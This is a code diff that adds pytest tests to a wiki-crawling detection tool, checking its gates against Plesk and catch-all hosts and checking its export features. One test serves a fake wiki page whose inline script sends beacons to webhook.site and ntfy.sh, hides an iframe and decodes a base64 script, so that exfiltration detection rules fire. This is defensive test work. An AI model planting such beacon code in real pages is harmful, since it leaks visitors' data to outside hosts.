@@ -1101,3 +1101,306 @@ def test_pass2_inline_tier_d_carrier_sandbox_triggering() -> None:
     assert len(sandbox_calls) == 1
     assert f"inline:{snap.dom_sha256}" in cache
     assert cache[f"inline:{snap.dom_sha256}"].verdict == BrowserDOMVerdict.CARRIER_SANDBOX_CONFIRMED
+
+
+def test_pass2_direct_seed_gate_g5_and_g7_not_bypassed_by_url_engine_hint(isolated_env) -> None:
+    """Verify Gate G5 & Gate G7 still reject Plesk/catch-all hosts when passed directly as /wiki.cgi seed URLs."""
+    eng, _ = isolated_env
+
+    class _DirectSeedPleskHandler(BaseHTTPRequestHandler):
+        def do_GET(self) -> None:  # noqa: N802
+            body = (
+                b"<!doctype html><html><head><title>Plesk Obsidian 18.0.81</title></head><body>"
+                b"<script>window.Plesk = {version: '18.0.81'};</script>"
+                b'<div class="plesk-ui-library">Sign in to Plesk</div>'
+                b"</body></html>"
+            )
+            self.send_response(200)
+            self.send_header("Content-Type", "text/html; charset=utf-8")
+            self.send_header("Content-Length", str(len(body)))
+            self.end_headers()
+            self.wfile.write(body)
+
+        def log_message(self, format: str, *args: object) -> None:  # noqa: A002
+            return
+
+    class _DirectSeedCatchAllHandler(BaseHTTPRequestHandler):
+        def do_GET(self) -> None:  # noqa: N802
+            body = (
+                b"<!doctype html><html><head><title>Generic Portal Shell</title></head><body>"
+                b"<div id='app'>Identical catch-all response body. "
+                b'<a href="/wiki.cgi?action=index">Index</a> '
+                b'<a href="/wiki.cgi?id=AlphaPage">Alpha</a> '
+                b'<a href="/wiki.cgi?id=BetaPage">Beta</a></div>'
+                b"</body></html>"
+            )
+            self.send_response(200)
+            self.send_header("Content-Type", "text/html; charset=utf-8")
+            self.send_header("Content-Length", str(len(body)))
+            self.end_headers()
+            self.wfile.write(body)
+
+        def log_message(self, format: str, *args: object) -> None:  # noqa: A002
+            return
+
+    with (
+        _serve(_DirectSeedPleskHandler) as (plesk_url, _),
+        _serve(_DirectSeedCatchAllHandler) as (catchall_url, _),
+    ):
+        with get_session(engine=eng) as session:
+            execute_pass2_crawl(
+                session,
+                Pass2JobConfig(
+                    name="Direct Seed G5 & G7 Enforcement",
+                    seed_urls=[
+                        f"{plesk_url}/wiki.cgi?action=rc",
+                        f"{catchall_url}/wiki.cgi?action=rc",
+                    ],
+                    concurrency=1,
+                    max_pages_per_wiki=6,
+                    max_depth=2,
+                    browser_engine="httpx",
+                ),
+            )
+            repo = WikiSpiderRepository(session)
+            all_targets = repo.list_wiki_targets(only_wikis=False, limit=20)
+            by_url = {t.candidate_url: t for t in all_targets}
+
+            plesk_row = next(t for u, t in by_url.items() if plesk_url in u)
+            assert plesk_row.is_wiki is False
+            assert plesk_row.ai_verdict == "rejected_non_wiki"
+            assert plesk_row.detected_app_name == "Plesk Obsidian"
+            assert plesk_row.protocol_verdict == "FALSE_WIKI_NON_WIKI_APP"
+            assert plesk_row.gate_rejection_counts_json.get("G5_NON_WIKI_APP_FINGERPRINT", 0) >= 1
+
+            ca_row = next(t for u, t in by_url.items() if catchall_url in u)
+            assert ca_row.is_wiki is False
+            assert ca_row.pass2_status == "rejected_catchall"
+            assert ca_row.ai_verdict == "rejected_non_wiki"
+            assert ca_row.protocol_verdict == "FALSE_WIKI_CATCHALL"
+            assert ca_row.gate_rejection_counts_json.get("G7_REVISION_CONTENT_DEDUP", 0) >= 2
+            # 2nd identical clone page must NOT have created duplicate WikiPage rows
+            assert ca_row.pages_crawled_count <= 1
+            assert ca_row.findings_count == 0
+
+
+def test_pass2_gate_g3_on_api_php_404_and_moinmoin_infolink_marker(isolated_env) -> None:
+    """Verify Gate G3 catches HTTP 404 on api.php/raw=1 endpoints and MoinMoin id='page'+action=infolink marker."""
+    from sentinal_wiki_spider.spider.app_fingerprints import has_authentic_wiki_markers
+
+    eng, _ = isolated_env
+
+    # 1. §5.2 MoinMoin id="page" + action=infolink authentic wiki marker
+    moin_html = (
+        '<html><head><title>FrontPage</title></head><body>'
+        '<div id="page"><a href="/FrontPage?action=infolink">Info</a><p>Moin page</p></div>'
+        "</body></html>"
+    )
+    assert "moinmoin_dom" in has_authentic_wiki_markers(html=moin_html)
+
+    # 2. HTTP 404 on api.php triggers Gate G3 instead of being ignored
+    class _Api404Handler(BaseHTTPRequestHandler):
+        def do_GET(self) -> None:  # noqa: N802
+            body = b'{"error": "not found"}'
+            self.send_response(404)
+            self.send_header("Content-Type", "application/json")
+            self.send_header("Content-Length", str(len(body)))
+            self.end_headers()
+            self.wfile.write(body)
+
+        def log_message(self, format: str, *args: object) -> None:  # noqa: A002
+            return
+
+    with _serve(_Api404Handler) as (api_url, _):
+        with get_session(engine=eng) as session:
+            execute_pass2_crawl(
+                session,
+                Pass2JobConfig(
+                    name="API 404 Gate G3 Check",
+                    seed_urls=[f"{api_url}/w/api.php?action=query&format=json"],
+                    concurrency=1,
+                    max_pages_per_wiki=2,
+                    max_depth=0,
+                    browser_engine="httpx",
+                ),
+            )
+            repo = WikiSpiderRepository(session)
+            row = next(t for t in repo.list_wiki_targets(only_wikis=False, limit=20) if api_url in t.candidate_url)
+            assert row.gate_rejection_counts_json.get("G3_HTTP_STATUS_AND_TOMBSTONE_GATE", 0) >= 1
+            assert row.pages_crawled_count == 0
+
+
+def test_pass2_live_selenium_runtime_telemetry_and_external_antibot_script_detection(isolated_env) -> None:
+    """Verify §6.1/§7.2/§7.3/§8.4: Pass 2 live Selenium CDP telemetry + external script srcs + inline carrier trigger Tier D rules."""
+    eng, _ = isolated_env
+    inline_b64_payload = base64.b64encode(
+        b"<script>navigator.sendBeacon('https://ntfy.sh/shmq-1791251472-test', 'ok');</script>"
+    ).decode("ascii")
+
+    class _RuntimeTierDWikiHandler(BaseHTTPRequestHandler):
+        def do_GET(self) -> None:  # noqa: N802
+            html = (
+                "<!doctype html><html><head><title>InjectedWikiPage</title>"
+                '<meta name="generator" content="UseModWiki 1.0">'
+                '<script src="https://g.alicdn.com/AWSC/AWSC/awsc.js"></script>'
+                "</head><body><hr>"
+                "<p>Routine welcome message with no visible Tier D keywords in prose.</p>"
+                "<script>"
+                "window.__baxia__ = { getFYModule: function() { return 'bx-ua=fast-load'; } };"
+                "const ifr = document.createElement('iframe');"
+                "ifr.setAttribute('style', 'width:2px;height:2px;border:0;');"
+                "ifr.src = 'about:blank';"
+                "document.body.appendChild(ifr);"
+                "navigator.sendBeacon('https://webhook.site/12345678-1234-1234-1234-1234567890ab', 'x5sec=1');"
+                f"const carrierDecoded = atob('{inline_b64_payload}');"
+                "</script>"
+                "<hr></body></html>"
+            ).encode()
+            self.send_response(200)
+            self.send_header("Content-Type", "text/html; charset=utf-8")
+            self.send_header("Content-Length", str(len(html)))
+            self.end_headers()
+            self.wfile.write(html)
+
+        def log_message(self, format: str, *args: object) -> None:  # noqa: A002
+            return
+
+    with _serve(_RuntimeTierDWikiHandler) as (wiki_url, _):
+        with get_session(engine=eng) as session:
+            summary = execute_pass2_crawl(
+                session,
+                Pass2JobConfig(
+                    name="Live Selenium CDP Tier D Runtime Test",
+                    seed_urls=[f"{wiki_url}/wiki.cgi?action=browse&id=InjectedWikiPage"],
+                    concurrency=1,
+                    max_pages_per_wiki=2,
+                    max_depth=0,
+                    browser_engine="selenium",
+                    browser_pool_size=1,
+                    headless=True,
+                    capture_screenshots=False,
+                    capture_cdp_har=True,
+                ),
+            )
+            assert summary["status"] == "completed"
+            repo = WikiSpiderRepository(session)
+            wiki = repo.list_wiki_targets(only_wikis=True, limit=10)[0]
+            detail = repo.get_wiki_detail(wiki.id)
+            assert detail is not None
+            hit_rules = {f["rule_id"] for f in detail["findings"]}
+            assert "SIG_ANTIBOT_SCRIPT_HARNESS" in hit_rules
+            assert "SIG_BAXIA_TOKEN_INTERCEPTOR" in hit_rules
+            assert "SIG_DOM_MUTATION_SCRIPT_INJECTION" in hit_rules
+            assert "SIG_SEND_BEACON_NO_CORS_LEAK" in hit_rules
+            assert "SIG_WEBHOOK_NTFY_EXFIL" in hit_rules
+            assert "SIG_NTFY_SWARM_TOPIC_STREAM" in hit_rules
+            assert wiki.ai_verdict == "confirmed_ai_swarm"
+
+
+def test_canonical_b_cooccur_and_export_include_rejected_api_cli(isolated_env) -> None:
+    """Verify canonical multi-lane B_cooccur formula and include_rejected wiring across API, CSV, JSONL, and CLI."""
+    from sentinal_wiki_spider.forensics.scoring import compute_cooccurrence_bonus
+
+    eng, _ = isolated_env
+
+    # 1. Canonical multi-lane B_cooccur formula
+    assert compute_cooccurrence_bonus(["SIG_STATE5_SIGNAL_TOKEN"]) == 0.0
+    assert compute_cooccurrence_bonus(["SIG_STATE5_SIGNAL_TOKEN", "SIG_DELIMITER_ENVELOPE"]) == 0.05
+    assert compute_cooccurrence_bonus(["SIG_STATE5_SIGNAL_TOKEN", "SIG_PROXY_CHAIN_URL"]) == 0.08
+    assert (
+        compute_cooccurrence_bonus(["SIG_STATE5_SIGNAL_TOKEN", "SIG_PROXY_CHAIN_URL", "SIG_WEBHOOK_NTFY_EXFIL"])
+        == 0.115
+    )
+    assert (
+        compute_cooccurrence_bonus(
+            [
+                "SIG_STATE5_SIGNAL_TOKEN",
+                "SIG_PROXY_CHAIN_URL",
+                "SIG_WEBHOOK_NTFY_EXFIL",
+                "SIG_JQP_SERVER_SIDE_FILTER",
+                "SIG_GET_DISGUISED_MUTATION",
+            ]
+        )
+        == 0.15
+    )
+
+    # 2. Seed one VERIFIED_TRUE_POSITIVE and one REJECTED_FALSE_POSITIVE finding to verify API/CLI filtering
+    with get_session(engine=eng) as session:
+        repo = WikiSpiderRepository(session)
+        wt = repo.upsert_wiki_target(
+            pass1_job_id=None,
+            ip_address="198.51.100.88",
+            port=443,
+            scheme="https",
+            hostname="export-test.example",
+            candidate_url="https://export-test.example/wiki.cgi",
+            is_alive=True,
+            is_wiki=True,
+            wiki_engine="usemod_prowiki",
+            wiki_confidence_score=0.95,
+        )
+        pg = repo.upsert_wiki_page(
+            wiki_target_id=wt.id,
+            pass2_job_id=None,
+            url="https://export-test.example/wiki.cgi?id=Test",
+            canonical_url="https://export-test.example/wiki.cgi?id=Test",
+            page_slug="Test",
+        )
+        rev = repo.add_revision_and_post(
+            page=pg,
+            sha256_raw="1" * 64,
+            raw_html_redacted="<p>test</p>",
+            cleaned_text_redacted="test",
+            author_handle="AgentExport1",
+        )
+        repo.add_finding(
+            wiki_target_id=wt.id,
+            page_id=pg.id,
+            revision_id=rev.id,
+            rule_id="SIG_STATE5_SIGNAL_TOKEN",
+            family="SWARM_COLLUSION",
+            technique_lane="post",
+            severity="critical",
+            confidence_score=0.95,
+            validation_verdict="VERIFIED_TRUE_POSITIVE",
+            semantic_status="SEMANTIC_MATCH",
+            matched_snippet="STATE5-CA",
+        )
+        repo.add_finding(
+            wiki_target_id=wt.id,
+            page_id=pg.id,
+            revision_id=rev.id,
+            rule_id="SIG_SEND_BEACON_NO_CORS_LEAK",
+            family="EXFIL_AND_OUTREACH",
+            technique_lane="probe",
+            severity="high",
+            confidence_score=0.0,
+            validation_verdict="REJECTED_FALSE_POSITIVE",
+            semantic_status="SEMANTIC_REJECTED",
+            matched_snippet="sendBeacon('/same-origin')",
+        )
+        session.commit()
+
+    with TestClient(app) as client:
+        r_default = client.get("/api/export?format=jsonl")
+        assert r_default.status_code == 200
+        rows_def = [json.loads(ln) for ln in r_default.text.splitlines() if ln.strip()]
+        assert len(rows_def) == 1
+        assert rows_def[0]["validation_verdict"] == "VERIFIED_TRUE_POSITIVE"
+        assert "semantic_status" in rows_def[0]
+
+        r_all = client.get("/api/export?format=jsonl&include_rejected=true")
+        assert r_all.status_code == 200
+        rows_all = [json.loads(ln) for ln in r_all.text.splitlines() if ln.strip()]
+        assert len(rows_all) == 2
+
+        r_csv = client.get("/api/export?format=csv")
+        assert r_csv.status_code == 200
+        header = r_csv.text.splitlines()[0]
+        assert "validation_verdict" in header
+        assert "semantic_status" in header
+
+    runner = CliRunner()
+    res_help = runner.invoke(cli_app, ["export", "--help"])
+    assert res_help.exit_code == 0
+    assert "--include-rejected" in res_help.output
